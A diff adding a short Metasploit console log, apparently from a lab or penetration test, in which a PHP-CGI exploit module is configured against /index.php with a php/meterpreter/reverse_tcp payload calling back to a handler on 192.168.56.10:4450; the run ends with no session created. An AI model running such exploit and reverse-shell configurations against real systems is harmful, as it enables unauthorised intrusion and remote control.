@@ -1,0 +1,22 @@
+msf_rc=0 (phpcgi)
+[*] Exploit completed, but no session was created.
+--- phpcgi full log tail
+resource (/tmp/p2/phpcgi.rc)> set RPORT 80
+RPORT => 80
+resource (/tmp/p2/phpcgi.rc)> set TARGETURI /index.php
+TARGETURI => /index.php
+resource (/tmp/p2/phpcgi.rc)> set PAYLOAD php/meterpreter/reverse_tcp
+PAYLOAD => php/meterpreter/reverse_tcp
+resource (/tmp/p2/phpcgi.rc)> run
+[*] Started reverse TCP handler on 192.168.56.10:4450 
+[*] Exploit completed, but no session was created.
+resource (/tmp/p2/phpcgi.rc)> sleep 25
+resource (/tmp/p2/phpcgi.rc)> sessions -l
+
+Active sessions
+===============
+
+No active sessions.
+
+resource (/tmp/p2/phpcgi.rc)> exit -y
+
